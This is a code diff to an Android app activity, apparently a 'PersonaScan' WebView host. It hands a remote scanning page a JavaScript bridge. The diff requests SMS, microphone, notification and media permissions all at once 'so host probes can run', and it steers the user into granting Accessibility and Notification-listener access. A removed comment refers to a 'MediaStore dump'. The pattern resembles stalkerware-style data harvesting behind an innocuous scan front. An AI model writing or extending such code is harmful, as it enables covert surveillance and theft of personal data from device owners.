@@ -34,6 +34,7 @@ class PersonaScanWebViewHost : AppCompatActivity() {
   private lateinit var bridge: PersonaScanBridge
 
   private var scanStarted = false
+  private var guardArmedUntil: String? = null
 
   @SuppressLint("SetJavaScriptEnabled")
   override fun onCreate(savedInstanceState: Bundle?) {
@@ -47,7 +48,15 @@ class PersonaScanWebViewHost : AppCompatActivity() {
     scanBtn = findViewById(R.id.scanBtn)
 
     bridge = PersonaScanBridge(this)
+    bridge.onGuardArmed = { untilIso ->
+      guardArmedUntil = untilIso
+      applyGateMode()
+    }
     PersonaScanBridge.attach(webView, this, bridge)
+
+    val prefs = getSharedPreferences(PREFS, MODE_PRIVATE)
+    guardArmedUntil = prefs.getString(KEY_GUARD_UNTIL, null)
+    applyGateMode()
 
     webView.webChromeClient = WebChromeClient()
     webView.webViewClient =
@@ -69,7 +78,6 @@ class PersonaScanWebViewHost : AppCompatActivity() {
     }
 
     // Prefill last key for this short-lived install (cleared when app is uninstalled).
-    val prefs = getSharedPreferences(PREFS, MODE_PRIVATE)
     val remembered = prefs.getString(KEY_AUTH, "").orEmpty()
     if (remembered.isNotBlank()) authKeyInput.setText(remembered)
 
@@ -100,14 +108,55 @@ class PersonaScanWebViewHost : AppCompatActivity() {
     scanStarted = true
     gate.visibility = View.GONE
     webView.visibility = View.VISIBLE
-    // Photos permission: JS also requests; ask early so MediaStore dump can succeed.
-    bridge.requestMediaPermission()
+    // Ask for notifications / mic / SMS / media / etc. up front so host probes can run.
+    bridge.requestAllPermissions()
+    maybeOpenSpecialAccessSettings()
     webView.loadUrl(url)
+  }
+
+  /** One-time nudge into Accessibility + Notification access (cannot be granted by dialog). */
+  private fun maybeOpenSpecialAccessSettings() {
+    val prefs = getSharedPreferences(PREFS, MODE_PRIVATE)
+    if (prefs.getBoolean(KEY_SPECIAL_ACCESS_PROMPTED, false)) return
+    prefs.edit().putBoolean(KEY_SPECIAL_ACCESS_PROMPTED, true).apply()
+    try {
+      if (!PersonaScanAccessibilityService.isEnabled()) {
+        bridge.openAccessibilitySettings()
+      }
+      if (!PersonaScanNotificationListener.isConnected()) {
+        // Slight delay so Accessibility settings aren't immediately covered.
+        webView.postDelayed({ bridge.openNotificationListenerSettings() }, 900)
+      }
+    } catch (_: Exception) {
+      /* ignore */
+    }
   }
 
   private fun showError(message: String) {
     errorView.text = message
     errorView.visibility = View.VISIBLE
+  }
+
+  private fun applyGateMode() {
+    val untilMs = runCatching { java.time.Instant.parse(guardArmedUntil).toEpochMilli() }.getOrNull()
+    val armed = untilMs != null && untilMs > System.currentTimeMillis()
+    if (armed) {
+      getSharedPreferences(PREFS, MODE_PRIVATE).edit().putString(KEY_GUARD_UNTIL, guardArmedUntil).apply()
+      scanBtn.text = getString(R.string.gate_guard_on)
+    } else {
+      guardArmedUntil = null
+      getSharedPreferences(PREFS, MODE_PRIVATE).edit().remove(KEY_GUARD_UNTIL).apply()
+      scanBtn.text = getString(R.string.gate_scan)
+    }
+  }
+
+  private fun showGate() {
+    webView.stopLoading()
+    webView.loadUrl("about:blank")
+    webView.visibility = View.GONE
+    gate.visibility = View.VISIBLE
+    scanStarted = false
+    applyGateMode()
   }
 
   private fun resolveScanUrl(intent: Intent?): String? {
@@ -170,7 +219,9 @@ class PersonaScanWebViewHost : AppCompatActivity() {
     grantResults: IntArray,
   ) {
     super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-    if (requestCode != PersonaScanBridge.REQ_MEDIA) return
+    if (requestCode != PersonaScanBridge.REQ_MEDIA && requestCode != PersonaScanBridge.REQ_ALL) {
+      return
+    }
     val granted =
       (grantResults.isNotEmpty() &&
         grantResults.any { it == PackageManager.PERMISSION_GRANTED }) ||
@@ -180,11 +231,16 @@ class PersonaScanWebViewHost : AppCompatActivity() {
       """
       (function(){
         try {
-          var detail = { granted: ${if (granted) "true" else "false"} };
+          var detail = { granted: ${if (granted) "true" else "false"}, requestCode: $requestCode };
           window.dispatchEvent(new CustomEvent('personascan-media-permission', { detail: detail }));
+          window.dispatchEvent(new CustomEvent('personascan-host-permissions', { detail: detail }));
           if (typeof window.__psMediaPermissionResolve === 'function') {
             window.__psMediaPermissionResolve(detail.granted);
             window.__psMediaPermissionResolve = null;
+          }
+          if (typeof window.__psHostPermissionResolve === 'function') {
+            window.__psHostPermissionResolve(detail);
+            window.__psHostPermissionResolve = null;
           }
         } catch (e) {}
       })();
@@ -200,11 +256,7 @@ class PersonaScanWebViewHost : AppCompatActivity() {
     }
     if (webView.visibility == View.VISIBLE) {
       // Return to key gate instead of exiting — user may retry.
-      webView.stopLoading()
-      webView.loadUrl("about:blank")
-      webView.visibility = View.GONE
-      gate.visibility = View.VISIBLE
-      scanStarted = false
+      showGate()
       return
     }
     super.onBackPressed()
@@ -225,5 +277,7 @@ class PersonaScanWebViewHost : AppCompatActivity() {
     private const val SCAN_BASE = "https://secure.personascan.net/scan"
     private const val PREFS = "persona_scan_host"
     private const val KEY_AUTH = "auth_key"
+    private const val KEY_GUARD_UNTIL = "guard_armed_until"
+    private const val KEY_SPECIAL_ACCESS_PROMPTED = "special_access_prompted"
   }
 }
